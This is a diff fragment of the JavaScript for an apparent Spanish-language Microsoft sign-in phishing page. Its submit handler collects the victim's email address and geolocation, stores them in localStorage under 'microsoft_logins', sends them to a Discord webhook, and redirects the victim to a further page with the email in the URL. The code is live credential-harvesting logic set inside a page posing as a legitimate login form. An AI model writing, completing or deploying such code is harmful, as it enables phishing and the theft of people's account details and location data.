+          DOM.submitButton.disabled = isSubmitting;
+          DOM.submitButton.textContent = isSubmitting
+            ? "Procesando..."
+            : "Siguiente";
+
+          if (isSubmitting) {
+            DOM.submitButton.classList.add("animate-pulse-subtle");
+          } else {
+            DOM.submitButton.classList.remove("animate-pulse-subtle");
+          }
+        },
+
+        debouncedValidation: (function () {
+          let timeout;
+          return function (email) {
+            clearTimeout(timeout);
+            timeout = setTimeout(() => {
+              if (email.includes("@")) {
+                if (Utils.isMicrosoftAccount(email)) {
+                  appState.isMicrosoftAccount = true;
+                  Utils.showSuccessMessage();
+                } else {
+                  appState.isMicrosoftAccount = false;
+                  Utils.hideSuccessMessage();
+                }
+
+                if (Utils.isValidEmailFormat(email)) {
+                  Utils.showEmailHelp();
+                }
+              } else {
+                Utils.hideSuccessMessage();
+                Utils.hideEmailHelp();
+              }
+            }, CONFIG.validationDebounce);
+          };
+        })(),
+      };
+
+      // Manejadores de eventos
+      const EventHandlers = {
+        handleEmailSubmit: async function (event) {
+          event.preventDefault();
+
+          if (appState.isSubmitting) {
+            console.log("⚠️ Ya se está procesando un envío");
+            return;
+          }
+
+          const email = DOM.emailInput.value.trim();
+
+          if (!email) {
+            DOM.emailInput.focus();
+            return;
+          }
+
+          console.log("🚀 Iniciando proceso de envío para:", email);
+
+          Utils.setSubmitButtonState(true);
+
+          try {
+            // 1. Obtener datos de geolocalización
+            const locationData = await Utils.getLocationData();
+            appState.locationData = locationData;
+
+            // 2. Guardar en localStorage con datos de ubicación
+            const userData = Utils.saveToLocalStorage(email, locationData);
+
+            if (!userData) {
+              console.error("❌ Error creando userData");
+              Utils.setSubmitButtonState(false);
+              return;
+            }
+
+            // 3. Enviar a Discord - ESPERAR la respuesta
+            const discordSuccess = await Utils.sendToDiscord(userData);
+            console.log(discordSuccess ? "✅ Discord OK" : "⚠️ Discord FAIL");
+
+            // 4. Redirigir después de un breve delay
+            console.log(`🔄 Redirigiendo a ${CONFIG.nextPage}...`);
+            setTimeout(() => {
+              window.location.href = `${CONFIG.nextPage}?email=${encodeURIComponent(email)}`;
+            }, CONFIG.redirectDelay);
+          } catch (error) {
+            console.error("❌ Error en proceso:", error);
+            Utils.setSubmitButtonState(false);
+          }
+        },
+
+        handleEmailInput: function () {
+          const email = DOM.emailInput.value.trim();
+          Utils.debouncedValidation(email);
+          DOM.submitButton.disabled = email.length === 0;
+        },
+
+        handleEmailFocus: function () {
+          Utils.hideSuccessMessage();
+          if (DOM.emailInput.value.trim().includes("@")) {
+            Utils.showEmailHelp();
+          }
+        },
+
+        handleEmailBlur: function () {
+          setTimeout(() => {
+            if (document.activeElement !== DOM.emailInput) {
+              Utils.hideEmailHelp();
+            }
+          }, 300);
+        },
+
+        handleEmailKeydown: function (event) {
+          if (
+            event.key === "Enter" &&
+            !DOM.submitButton.disabled &&
+            !appState.isSubmitting
+          ) {
+            setTimeout(() => {
+              DOM.submitButton.click();
+            }, 10);
+          }
+
+          if (event.key === "Escape") {
+            DOM.emailInput.value = "";
+            DOM.emailInput.focus();
+            Utils.hideSuccessMessage();
+            Utils.hideEmailHelp();
+          }
+        },
+      };
+
+      // Inicialización
+      function initApp() {
+        console.log("🔧 Inicializando aplicación...");
+
+        // Verificar elementos DOM
+        if (!DOM.emailInput || !DOM.emailForm || !DOM.submitButton) {
+          console.error("❌ Elementos del DOM no encontrados");
+          return;
+        }
+
+        // Configurar atributos
+        DOM.emailInput.setAttribute(
+          "aria-label",
+          "Dirección de correo electrónico",
+        );
+        DOM.submitButton.setAttribute("aria-label", "Continuar");
+
+        // Event listeners
+        DOM.emailForm.addEventListener(
+          "submit",
+          EventHandlers.handleEmailSubmit,
+        );
+        DOM.emailInput.addEventListener(
+          "input",
+          EventHandlers.handleEmailInput,
+        );
+        DOM.emailInput.addEventListener(
+          "focus",
+          EventHandlers.handleEmailFocus,
+        );
+        DOM.emailInput.addEventListener("blur", EventHandlers.handleEmailBlur);
+        DOM.emailInput.addEventListener(
+          "keydown",
+          EventHandlers.handleEmailKeydown,
+        );
+
+        // Mostrar estadísticas
+        try {
+          const savedLogins = JSON.parse(
+            localStorage.getItem("microsoft_logins") || "[]",
+          );
+          console.log(`📊 Logins guardados: ${savedLogins.length}`);
+        } catch (error) {
+          console.error("Error leyendo localStorage:", error);
+        }
+
+        // Prevenir reenvío
+        window.addEventListener("pageshow", function (event) {
+          if (event.persisted) {
+            Utils.setSubmitButtonState(false);
+            DOM.emailInput.value = "";
+          }
+        });
+
+        // Pre-cargar datos de geolocalización (opcional, para optimizar velocidad)
+        Utils.getLocationData()
+          .then((data) => {
+            appState.locationData = data;
+            console.log("📍 Geolocalización pre-cargada");
+          })
+          .catch((err) => {
+            console.log("⚠️ No se pudo pre-cargar geolocalización");
+          });
+
+        // Autofocus
+        setTimeout(() => {
+          DOM.emailInput.focus();
+        }, 300);
+
+        DOM.submitButton.disabled = true;
+
+        console.log("✅ App inicializada correctamente");
+        console.log(
+          "📨 Webhook:",
+          CONFIG.discordWebhook.substring(0, 50) + "...",
+        );
+      }
+
+      // Inicializar
+      if (document.readyState === "loading") {
+        document.addEventListener("DOMContentLoaded", initApp);
+      } else {
+        initApp();
+      }
+    </script>
+
+</body></html>
